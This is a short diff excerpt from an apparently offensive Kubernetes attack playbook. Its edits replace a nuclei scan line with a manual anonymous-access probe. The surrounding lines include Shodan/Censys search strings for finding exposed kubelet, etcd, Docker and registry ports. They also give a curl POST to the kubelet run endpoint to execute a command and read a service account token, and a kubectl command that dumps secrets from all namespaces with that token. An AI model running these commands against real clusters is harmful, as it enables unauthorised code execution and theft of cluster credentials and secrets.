@@ -201,8 +201,7 @@ curl -sk https://$TARGET/version
 # Shodan/Censys intent
 #   port:10250 ssl:true 404 | port:10255 | port:2379 product:etcd
 #   port:2375 'docker/1.' | port:5000 "repositories" and "/v2/"
-# nuclei quick pass
-nuclei -u https://$TARGET -t http/ -tags kubernetes,ingress-nginx,etcd,argo,portainer
+# Manual probe: GET https://$TARGET/api, /apis, /api/v1/pods (anonymous access)
 ```
 
 ### Phase 2 — kubelet 10250 anonymous read → exec → SA token (HIGHEST VALUE)
@@ -223,7 +222,7 @@ curl -sk -XPOST "https://$NODE:10250/run/<ns>/<pod>/<container>" -d "cmd=cat /va
 kubectl --server=https://$APISERVER --certificate-authority=ca.crt --token=eyJ... get secrets --all-namespaces
 ```
 
-Automated: `serain/kubelet-anon-rce`, `kube-hunter`, nuclei `kubelet` tags. Detection nuance: a `Forbidden (user=system:anonymous...)` on `/pods` means anonymous is blocked → stop.
+Automated: `serain/kubelet-anon-rce`, `kube-hunter`. Detection nuance: a `Forbidden (user=system:anonymous...)` on `/pods` means anonymous is blocked → stop.
 
 ### Phase 3 — etcd 2379 unauthenticated keyspace dump
 
